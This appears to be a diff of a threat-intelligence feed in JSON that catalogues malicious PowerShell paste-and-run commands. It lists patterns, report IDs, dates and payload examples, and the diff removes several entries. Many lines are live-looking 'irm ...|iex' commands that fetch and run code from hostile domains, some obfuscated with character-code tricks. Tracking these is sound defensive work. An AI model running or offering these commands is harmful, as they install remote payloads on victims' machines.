@@ -1,18 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 22,
-    "ReportCount": 22,
-    "FirstSeen": "2026-12-01T03:03:05.376000+00:00",
+    "DistinctPayloadCount": 15,
+    "ReportCount": 15,
+    "FirstSeen": "2026-12-01T08:27:00.377000+00:00",
     "LastSeen": "2026-12-08T01:49:14.024000+00:00",
     "ReportIds": [
-      "cmx443r740e5k0oml5c2gq4q5",
-      "cmx44avyr0eh30oml5ply8496",
-      "cmx44d5o50elt0omlc7wbw5hc",
-      "cmx44ebc20eoh0omlff2bdvig",
-      "cmx44ekdq0ep80omlfpkwegwt",
-      "cmx44gj5k0eu80oml5or00qyn",
-      "cmx44t17h0fd30oml163rb9ib",
       "cmx4fobbl003i0omlf8v0d8v9",
       "cmx4sw78x019d0omlc5gfwn1x",
       "cmx5olom209ym0oml58cxaomx",
@@ -43,15 +36,8 @@
       "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
-      "irm 'codes-veri.beer/2f352e752a80f71f'|iex;",
-      "irm 'codes-veri.beer/373054c18c41f1b0'|iex;",
-      "irm 'codes-veri.beer/5c5b75ec2d7cfce6'|iex;",
-      "irm 'codes-veri.beer/679e1bde16ae6170'|iex;",
       "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
-      "irm 'codes-veri.beer/a32fff23a65c0122'|iex;",
-      "irm 'codes-veri.beer/c785fa10b1ccf894'|iex;",
-      "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
-      "irm 'codes-veri.beer/f875d107716de394'|iex;"
+      "irm 'codes-veri.beer/c785fa10b1ccf894'|iex;"
     ]
   },
   {
@@ -733,19 +719,6 @@
     ],
     "PayloadExamples": [
       "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb[.]com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\""
-    ]
-  },
-  {
-    "Pattern": "powershell \"for(){$tkud={&($($xlql='';(0x69, 0x65, 0x78)|%{$xlql=$xlql+[char]$_};$xlql)) $($u='https://' + 'apyo.org/Lhe0'; & {&($($ypxt='';(0x69, 0x72, 0x6d)|%{$ypxt=$ypxt+[char]$_};$ypxt)) $u})}; $x={& $tkud}; & $x;break}\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T03:28:31.458000+00:00",
-    "LastSeen": "2026-12-01T03:28:31.458000+00:00",
-    "ReportIds": [
-      "cmx450gpp0fq20omlq65gehve"
-    ],
-    "PayloadExamples": [
-      "powershell \"for(){$tkud={&($($xlql='';(0x69, 0x65, 0x78)|%{$xlql=$xlql+[char]$_};$xlql)) $($u='https://' + 'apyo[.]org/Lhe0'; & {&($($ypxt='';(0x69, 0x72, 0x6d)|%{$ypxt=$ypxt+[char]$_};$ypxt)) $u})}; $x={& $tkud}; & $x;break}\""
     ]
   },
   {
